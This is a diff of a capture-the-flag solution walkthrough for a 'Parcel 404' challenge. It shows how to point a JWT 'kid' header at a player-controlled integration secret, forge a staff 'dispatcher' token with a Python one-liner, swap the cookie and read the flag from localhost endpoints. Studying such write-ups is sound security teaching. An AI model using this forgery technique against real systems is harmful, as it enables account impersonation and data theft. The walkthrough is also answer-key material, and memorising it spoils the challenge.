@@ -1,6 +1,12 @@
 # Parcel 404 Solution Walkthrough
 
-This challenge is solved by abusing the JWT `kid` header. ByteExpress signs normal customer tokens with `/app/keys/customer-v1.key`, but verification accepts a user-controlled `kid` and resolves it as a file path. The carrier integration feature lets a customer write an attacker-controlled signing secret under `/app/integrations`, so the player can point `kid` at that file, sign their own token, impersonate the internal `dispatcher` account, and read the lost parcel manifest.
+This challenge is solved by abusing the JWT `kid` header. ByteExpress signs normal
+customer tokens with `/app/keys/customer-v1.key`, but verification takes the `kid`
+from the token and resolves it as a key file path under `/app/keys`. The carrier
+integration feature lets a customer write an attacker-controlled signing secret to
+`/app/keys/integrations/<id>/<name>.key`, so the player can point `kid` at that file,
+sign their own token, impersonate the internal `dispatcher` account, and read the
+lost parcel manifest.
 
 ## Manual Path
 
@@ -32,7 +38,7 @@ dispatcher
 
 That tells you `dispatcher` is a real internal identity worth investigating.
 
-### 2. Find The Dispatch Clue
+### 2. Find The Dispatch Console
 
 Visit:
 
@@ -40,15 +46,18 @@ Visit:
 http://localhost:5000/faq
 ```
 
-The FAQ says parcels that cannot be automatically classified are transferred to a dispatch queue. This points toward staff or dispatch functionality.
-
-You can also inspect static frontend code. The staff console script reveals that dispatch data is fetched from:
+The FAQ says parcels that cannot be automatically classified are worked from the
+dispatch console, and that the console is linked from your account. Register and log
+in (next step); the account page then shows an **Open dispatch console** link to:
 
 ```text
-/api/dispatch/parcels
+http://localhost:5000/staff
 ```
 
-That endpoint requires staff access, so a normal customer token is not enough.
+The console shell loads for any logged-in user, but its data endpoints
+(`/api/dispatch/queues`, `/api/dispatch/parcels`, `/api/dispatch/manifests/<tracking>`)
+require a staff account, so a normal customer token is not enough. The staff JS
+(`/static/staff.js`) names those endpoints in a comment at the top.
 
 ### 3. Create A Customer Account
 
@@ -99,9 +108,8 @@ Or directly visit:
 http://localhost:5000/settings/integrations
 ```
 
-Create an integration with values you control. The webhook URL does not need to be reachable.
-
-Example:
+Create an integration with values you control. The webhook URL does not need to be
+reachable.
 
 ```text
 Name: test
@@ -109,25 +117,19 @@ Webhook URL: https://example.invalid/hook
 Signing Secret: a
 ```
 
-After creation, the page lists a Signing Reference. It will look like:
+After creation, the page lists a **Signing Reference**. It will look like:
 
 ```text
 integrations/1/test
 ```
 
-The number may be different on your instance. For example, if your page shows:
-
-```text
-integrations/4/test
-```
-
-then use that exact value in the next step.
+The number may be different on your instance. Use the exact value your page shows.
 
 The important relationship is:
 
 ```text
-Signing Secret  = the key used to sign the forged JWT
-Signing Reference = the path fragment used in the forged JWT header kid
+Signing Secret    = the key used to sign the forged JWT
+Signing Reference = the value to put in the forged JWT header "kid"
 ```
 
 ### 5. Understand The JWT Trick
@@ -142,161 +144,108 @@ A normal customer JWT has a header like:
 }
 ```
 
-The server verifies that token using:
+The server verifies that token by loading the key file:
 
 ```text
 /app/keys/customer-v1.key
 ```
 
-But the vulnerable code appends `.key` to the `kid` value and allows traversal into `/app/integrations`.
-
-If your Signing Reference is:
-
-```text
-integrations/4/test
-```
-
-then the forged `kid` should be:
+The vulnerable code appends `.key` to whatever `kid` you send and loads that file, as
+long as it resolves inside `/app/keys`. Carrier integration secrets are stored at:
 
 ```text
-../integrations/4/test
+/app/keys/integrations/<id>/<name>.key
 ```
 
-The server starts from `/app/keys`, applies `../integrations/4/test.key`, and ends up reading:
+so a `kid` equal to your Signing Reference, e.g.:
 
 ```text
-/app/integrations/4/test.key
+integrations/1/test
 ```
 
-That file contains the Signing Secret you chose, such as:
+resolves to:
 
 ```text
-a
+/app/keys/integrations/1/test.key
 ```
 
-So you can sign a token that the server will accept.
+which contains the Signing Secret you chose. You can now sign a token the server
+will accept.
 
-### 6. Forge The Dispatcher Token With JWT.io
+### 6. Forge The Dispatcher Token
 
-Open:
-
-```text
-https://jwt.io
-```
-
-Paste your current `token` cookie into the encoded JWT box.
-
-Change the header to:
+Header:
 
 ```json
 {
   "alg": "HS256",
-  "kid": "../integrations/4/test",
+  "kid": "integrations/1/test",
   "typ": "JWT"
 }
 ```
 
-Replace `../integrations/4/test` with your actual Signing Reference prefixed by `../`.
-
-Change the payload to:
+Payload:
 
 ```json
 {
   "sub": "dispatcher",
-  "role": "customer",
   "aud": "byteexpress",
   "iat": 1786499121,
   "exp": 1990000000
 }
 ```
 
-The important claim is:
+The important claim is `sub: dispatcher`. Staff authorization looks up the database
+account named by `sub` and checks its `is_staff` flag; the seeded `dispatcher`
+account is staff, so the forged token becomes staff-authorized. There is no `role`
+claim -- it is not used.
 
-```text
-sub: dispatcher
+Sign with the exact Signing Secret from your integration (HS256, secret not base64
+encoded). Common failure causes: wrong integration id/name in `kid`, secret
+mismatch, `iat` in the future, `exp` already expired.
+
+You can use https://jwt.io, or generate it locally:
+
+```powershell
+python -c "import jwt,time; print(jwt.encode({'sub':'dispatcher','aud':'byteexpress','iat':int(time.time())-60,'exp':1990000000}, 'a', algorithm='HS256', headers={'kid':'integrations/1/test','typ':'JWT'}))"
 ```
 
-Staff authorization checks the database account named by `sub`. The seeded `dispatcher` account is a staff account, so the forged token becomes staff-authorized.
-
-In JWT.io's signature section, enter the exact Signing Secret from your integration.
-
-Example:
-
-```text
-a
-```
-
-Do not enable:
-
-```text
-secret base64 encoded
-```
-
-If your token is rejected, the most common causes are:
-
-- The `kid` uses the wrong integration id or name.
-- The `kid` is missing the leading `../`.
-- The Signing Secret in JWT.io does not exactly match the integration secret.
-- `secret base64 encoded` is enabled.
-- The `iat` value is in the future compared to the server.
-- The `exp` value is already expired.
-
-To avoid timestamp issues, set `iat` to a time in the past and `exp` to a time in the future.
+Replace `a` with your Signing Secret and `integrations/1/test` with your Signing
+Reference.
 
 ### 7. Replace The Browser Cookie
 
-Copy the newly generated JWT from JWT.io.
-
-In Chrome or Edge:
-
-1. Open DevTools.
-2. Go to the Application tab.
-3. Expand Cookies.
-4. Select `http://localhost:5000`.
-5. Find the cookie named `token`.
-6. Replace its value with the forged JWT.
-7. Press Enter to save it.
-
-The browser is now sending the forged `dispatcher` token.
+In Chrome or Edge: DevTools -> Application -> Cookies -> `http://localhost:5000` ->
+replace the value of the `token` cookie with the forged JWT -> Enter.
 
 ### 8. Access Dispatch Data
 
-Open the staff console after replacing the cookie:
+Reload:
 
 ```text
 http://localhost:5000/staff
 ```
 
-The visible dropdown only shows routine queues such as `active`, `delivered`, and `investigation`.
-
-Open DevTools, go to the Network tab, and change the dropdown once so the browser requests:
-
-```text
-/api/dispatch/parcels?status=active
-```
-
-Inspect that response's headers. The server exposes a staff-only status catalogue:
+The console now loads the queue list from `/api/dispatch/queues` and shows every
+queue with a parcel count, including one the routine dropdown never mentioned:
 
 ```text
-X-Dispatch-Status-Catalog: active, sorting, investigation, in_transit, delivered, returned, rejected, lost
+lost (1)
 ```
 
-That tells you `lost` is a valid dispatch status even though it is not part of the normal visible dropdown.
-
-Now request the lost parcel list:
+Select it (or request it directly):
 
 ```text
 http://localhost:5000/api/dispatch/parcels?status=lost
 ```
 
-You should receive JSON similar to:
+Response:
 
 ```json
 [
   {
     "classification": "SEALED",
-    "description": "???",
-    "manifest": "/api/dispatch/manifests/0123456789",
+    "manifest": "/api/dispatch/manifests/CYB-404",
     "recipient": "CLASSIFIED",
     "sender": "CYBERBLITZ",
     "status": "lost",
@@ -305,28 +254,17 @@ You should receive JSON similar to:
 ]
 ```
 
-The exact manifest id will be different.
-
-Copy the `manifest` value and visit it:
+Follow the `manifest` URL:
 
 ```text
-http://localhost:5000/api/dispatch/manifests/0123456789
+http://localhost:5000/api/dispatch/manifests/CYB-404
 ```
-
-The response contains the full parcel record. The flag is in:
-
-```text
-contents
-```
-
-Example response shape:
 
 ```json
 {
   "classification": "SEALED",
   "contents": "CYBLTZ2026{example_flag}",
-  "description": "???",
-  "manifest_id": "0123456789",
+  "handled_by": null,
   "recipient": "CLASSIFIED",
   "sender": "CYBERBLITZ",
   "status": "lost",
@@ -335,28 +273,6 @@ Example response shape:
 ```
 
 The value of `contents` is the flag.
-
-## Manual Token Generation Without JWT.io
-
-If JWT.io is awkward, generate the forged token locally:
-
-```powershell
-python -c "import jwt,time; print(jwt.encode({'sub':'dispatcher','role':'customer','aud':'byteexpress','iat':int(time.time())-60,'exp':1990000000}, 'a', algorithm='HS256', headers={'kid':'../integrations/4/test','typ':'JWT'}))"
-```
-
-Replace:
-
-```text
-a
-```
-
-with your Signing Secret, and replace:
-
-```text
-../integrations/4/test
-```
-
-with `../` plus your Signing Reference.
 
 ## Automated Solve
 
@@ -376,32 +292,27 @@ Expected output is the flag.
 
 ## What The Automated Script Does
 
-The script follows the same path as the manual solve:
-
 1. Registers a random customer account.
 2. Logs in and receives a normal customer JWT.
 3. Creates a carrier integration with a random Signing Secret.
 4. Reads the returned Signing Reference.
-5. Builds a traversal `kid` by prepending `../` to that Signing Reference.
-6. Signs a new JWT with `sub` set to `dispatcher`.
-7. Replaces the session cookie with the forged token.
-8. Requests `/api/dispatch/parcels?status=lost`.
-9. Follows the returned manifest URL.
-10. Prints the `contents` field as the flag.
-
+5. Signs a new JWT with `kid` set to that Signing Reference and `sub` set to `dispatcher`.
+6. Replaces the session cookie with the forged token.
+7. Requests `/api/dispatch/parcels?status=lost`.
+8. Follows the returned manifest URL.
+9. Prints the `contents` field as the flag.
 
 ## Changing The Standardized Flag
-
 
 ```text
 src/database.py
 ```
 
-Specifically, change:
+Change:
 
 ```python
 DEFAULT_FLAG = "CYBLTZ2026{example_flag}"
 ```
 
-The seeded lost parcel `CYB-404` uses `DEFAULT_FLAG`, so no other source file in `src/` needs to be changed for the application itself.
-
+The seeded lost parcel `CYB-404` uses `DEFAULT_FLAG` (or the `FLAG` environment
+variable when set), so no other source file needs to change.
